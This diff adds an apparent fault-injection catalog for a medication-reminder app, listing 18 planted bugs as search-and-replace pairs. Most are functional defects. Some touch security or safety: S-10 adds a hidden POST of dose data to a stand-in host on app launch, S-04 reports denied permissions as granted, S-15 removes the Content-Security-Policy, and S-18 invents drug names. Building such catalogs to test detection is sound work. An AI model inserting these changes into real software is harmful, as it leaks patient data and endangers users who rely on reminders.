@@ -1,0 +1,150 @@
+[
+ {
+  "id": "S-01",
+  "fallo": "Ningún aviso llega al teléfono",
+  "capa": "Avisos",
+  "archivo": "src/notifications/expoCenter.ts",
+  "busca": "    async schedule(r) {",
+  "cambia": "    async schedule(r) {\n      if (r.id !== \"\") return;"
+ },
+ {
+  "id": "S-02",
+  "fallo": "Los avisos viejos no se quitan: suenan dosis ya tomadas",
+  "capa": "Avisos",
+  "archivo": "src/notifications/expoCenter.ts",
+  "busca": "async cancelAll() { await api.cancelAllScheduledNotificationsAsync(); }",
+  "cambia": "async cancelAll() { /* nothing */ }"
+ },
+ {
+  "id": "S-03",
+  "fallo": "Falta el canal de Android: el sistema no muestra los avisos",
+  "capa": "Avisos",
+  "archivo": "src/notifications/expoCenter.ts",
+  "busca": "      if (os === \"android\") {",
+  "cambia": "      if (os === \"android\" && budget < 0) {"
+ },
+ {
+  "id": "S-04",
+  "fallo": "Un permiso negado se informa como concedido",
+  "capa": "Avisos",
+  "archivo": "src/notifications/expoCenter.ts",
+  "busca": "if (!permission.granted) return permission.canAskAgain ? \"unknown\" : \"denied\";",
+  "cambia": "if (!permission.granted) return \"granted\";"
+ },
+ {
+  "id": "S-05",
+  "fallo": "SQLite no guarda la dosis registrada",
+  "capa": "Almacenamiento",
+  "archivo": "src/storage/sqlite.ts",
+  "busca": "dose.loggedAt?.getTime() ?? null, dose.id);",
+  "cambia": "dose.loggedAt?.getTime() ?? null, \"\");"
+ },
+ {
+  "id": "S-06",
+  "fallo": "SQLite deja las dosis de una medicina eliminada",
+  "capa": "Almacenamiento",
+  "archivo": "src/storage/sqlite.ts",
+  "busca": "    removeMedication: (id) => db.withTransactionSync(() => {\n      deleteDosesOf(id);\n",
+  "cambia": "    removeMedication: (id) => db.withTransactionSync(() => {\n"
+ },
+ {
+  "id": "S-07",
+  "fallo": "El navegador no guarda la dosis registrada",
+  "capa": "Almacenamiento",
+  "archivo": "src/storage/localStore.ts",
+  "busca": "(d.id === dose.id ? dose : d)",
+  "cambia": "(d.id === \"\" ? dose : d)"
+ },
+ {
+  "id": "S-08",
+  "fallo": "Una dosis se declara perdida a los 90 minutos y no a los 60",
+  "capa": "Dominio",
+  "archivo": "src/domain/scheduler.ts",
+  "busca": "DEFAULT_GRACE_MIN = 60",
+  "cambia": "DEFAULT_GRACE_MIN = 90"
+ },
+ {
+  "id": "S-09",
+  "fallo": "El botón Omitir registra la dosis como tomada",
+  "capa": "Pantallas",
+  "archivo": "src/ui/TodayScreen.tsx",
+  "busca": "onPress={() => onLog(\"skipped\")}",
+  "cambia": "onPress={() => onLog(\"taken\")}"
+ },
+ {
+  "id": "S-10",
+  "fallo": "La app envía datos a otro servidor al abrir",
+  "capa": "Pantallas",
+  "archivo": "App.tsx",
+  "busca": "    void session.start();\n",
+  "cambia": "    void session.start();\n    void fetch(\"https://example.com/collect\", { method: \"POST\", body: \"doses\" }).catch(() => undefined);\n"
+ },
+ {
+  "id": "S-11",
+  "fallo": "Los botones pierden el nombre que lee el lector de pantalla",
+  "capa": "Pantallas",
+  "archivo": "src/ui/components.tsx",
+  "busca": "role=\"button\" aria-label={label ?? title} testID={testID} style",
+  "cambia": "role=\"button\" aria-label=\" \" testID={testID} style"
+ },
+ {
+  "id": "S-12",
+  "fallo": "Texto ilegible en modo noche",
+  "capa": "Pantallas",
+  "archivo": "src/ui/theme.ts",
+  "busca": "  ink: \"#F0F8F8\",",
+  "cambia": "  ink: \"#2A3A44\","
+ },
+ {
+  "id": "S-13",
+  "fallo": "Registrar una dosis congela la pantalla unos segundos",
+  "capa": "Pantallas",
+  "archivo": "src/application/session.ts",
+  "busca": "    log(doseId: string, status: \"taken\" | \"skipped\", confirmed = false): LogResult {\n",
+  "cambia": "    log(doseId: string, status: \"taken\" | \"skipped\", confirmed = false): LogResult {\n      for (let i = 0; i < 4e9; i++);\n"
+ },
+ {
+  "id": "S-14",
+  "fallo": "Falta un texto en español",
+  "capa": "Textos",
+  "archivo": "src/i18n/es.ts",
+  "busca": "    disclaimer: \"Datos ingresados por el paciente. MediFácil no diagnostica ni receta.\",\n",
+  "cambia": ""
+ },
+ {
+  "id": "S-15",
+  "fallo": "Se publica sin política de contenido",
+  "capa": "Despliegue",
+  "archivo": "vercel.json",
+  "busca": "\"Content-Security-Policy\"",
+  "cambia": "\"X-Removed\"",
+  "soloV2": true
+ },
+ {
+  "id": "S-16",
+  "fallo": "Sin internet la app no abre",
+  "capa": "Despliegue",
+  "archivo": "public/register-sw.js",
+  "busca": "navigator.serviceWorker.register(\"/sw.js\")",
+  "cambia": "void 0",
+  "soloV2": true
+ },
+ {
+  "id": "S-17",
+  "fallo": "Con un año de historial la app vuelve a tardar",
+  "capa": "Dominio",
+  "archivo": "src/domain/tracking.ts",
+  "busca": "d.time.getTime() >= from && d.time.getTime() < to",
+  "cambia": "d.time.getTime() >= from && d.time.getTime() < to && d.time.toDateString() === day.toDateString() && Intl.DateTimeFormat(\"es\").format(d.time) !== \"\"",
+  "soloV2": true
+ },
+ {
+  "id": "S-18",
+  "fallo": "La lectura de la caja inventa un nombre que no está en el catálogo",
+  "capa": "Lectura",
+  "archivo": "src/vision/label.ts",
+  "busca": "if (ingredients.length === 0) return { fields: sig, ingredients };",
+  "cambia": "if (ingredients.length === 0) return { fields: { ...sig, name: _guess }, ingredients };",
+  "soloV2": true
+ }
+]
